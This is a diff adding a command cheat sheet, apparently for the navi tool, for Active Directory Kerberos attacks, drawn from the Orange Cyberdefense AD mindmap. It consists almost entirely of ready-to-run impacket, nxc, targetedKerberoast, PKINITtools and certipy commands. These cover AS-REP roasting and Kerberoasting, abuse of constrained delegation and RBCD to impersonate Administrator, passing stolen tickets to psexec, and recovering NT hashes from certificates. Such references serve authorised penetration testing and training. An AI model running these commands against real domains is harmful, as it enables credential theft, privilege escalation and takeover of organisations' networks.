@@ -1,0 +1,89 @@
+% ad, kerberos, roasting, delegation
+@ vars-common
+
+; Source: Orange Cyberdefense AD mindmap (Kerberos columns).
+
+$ ccache: fdfind -t f -e ccache . 2>/dev/null
+
+; ---- Roasting ----
+
+# AS-REP roast (users without pre-auth), no creds
+GetNPUsers.py '<domain>/' -usersfile <users_file> -format hashcat -outputfile asrep.txt -dc-ip <dc_ip>
+
+# AS-REP roast, authenticated (finds all eligible)
+nxc ldap <dc_ip> -u '<user>' -p '<password>' --asreproast asrep.txt
+
+# Kerberoast (request TGS for SPN accounts)
+GetUserSPNs.py -request -dc-ip <dc_ip> -outputfile kerberoast.txt '<domain>/<user>:<password>'
+
+# Kerberoast one user, with pass-the-hash
+GetUserSPNs.py -request-user '<target_user>' -hashes ':<hash>' -dc-ip <dc_ip> -outputfile kerberoast.txt '<domain>/<user>'
+
+# Kerberoast forcing RC4 (etype 23 -> hashcat 13100, easier than AES)
+GetUserSPNs.py -request -dc-ip <dc_ip> '<domain>/<user>:<password>'
+
+# Kerberoast via nxc
+nxc ldap <dc_ip> -u '<user>' -p '<password>' --kerberoasting kerberoast.txt
+
+# Targeted kerberoast (set SPN on a user you control, roast, remove)
+nxc ldap <dc_ip> -u '<user>' -p '<password>' --targeted-kerberoast '<target_user>'
+
+# Targeted kerberoast every writable user (targetedKerberoast.py, verbose)
+targetedKerberoast.py -v -d '<domain>' -u '<user>' -p '<password>'
+
+# Targeted kerberoast with NT hash
+targetedKerberoast.py -v -d '<domain>' -u '<user>' -H '<hash>'
+
+# Targeted kerberoast one target, save hashes to file
+targetedKerberoast.py -v -d '<domain>' -u '<user>' -p '<password>' --request-user '<target_user>' -o kerberoast.txt
+
+; ---- Find delegation ----
+
+# overview of delegation (unconstrained / constrained / RBCD)
+findDelegation.py -dc-ip <dc_ip> '<domain>/<user>:<password>'
+
+# via nxc
+nxc ldap <dc_ip> -u '<user>' -p '<password>' --find-delegation
+
+; ---- Constrained delegation (impersonate via S4U) ----
+
+# request a service ticket as another user (constrained delegation)
+getST.py -spn '<spn>' -impersonate Administrator -dc-ip <dc_ip> '<domain>/<user>:<password>'
+
+# switch the service of an existing ST (-altservice)
+getST.py -spn '<spn>' -impersonate Administrator -altservice cifs -dc-ip <dc_ip> '<domain>/<user>:<password>'
+
+; ---- Resource-Based Constrained Delegation (RBCD) ----
+
+# 1. add a computer account (needs MachineAccountQuota > 0)
+addcomputer.py -computer-name 'ATTACK$' -computer-pass '<password>' -dc-ip <dc_ip> '<domain>/<user>:<password>'
+
+# 2. write msDS-AllowedToActOnBehalfOfOtherIdentity on the target
+rbcd.py -delegate-from 'ATTACK$' -delegate-to '<target>$' -action write -dc-ip <dc_ip> '<domain>/<user>:<password>'
+
+# 3. S4U to get a ticket as admin on the target
+getST.py -spn 'cifs/<target_fqdn>' -impersonate Administrator -dc-ip <dc_ip> '<domain>/ATTACK$:<password>'
+
+; ---- Use tickets ----
+
+# set the current ticket for impacket tools
+export KRB5CCNAME=<ccache>
+
+# then authenticate with -k -no-pass (use FQDN)
+psexec.py -k -no-pass '<domain>/<user>@<target_fqdn>'
+
+# extract NT hash from a PKINIT AS-REP key (UnPAC-the-hash)
+getTGT.py '<domain>/<user>' -dc-ip <dc_ip>
+
+; ---- PKINITtools: cert -> TGT -> NT hash (not installed: git clone dirkjanm/PKINITtools) ----
+
+# get a TGT from a PFX (PKINIT), saving the AS-REP key
+python3 gettgtpkinit.py -cert-pfx <pfx_file> -pfx-pass '<pfx_password>' '<domain>/<user>' tgt.ccache
+
+# recover the NT hash from that AS-REP key (UnPAC-the-hash)
+python3 getnthash.py -key '<asrep_key>' '<domain>/<user>'
+
+; ---- certipy does the same end to end (installed) ----
+
+# PFX -> TGT + NT hash in one step
+certipy auth -pfx <pfx_file> -dc-ip <dc_ip>
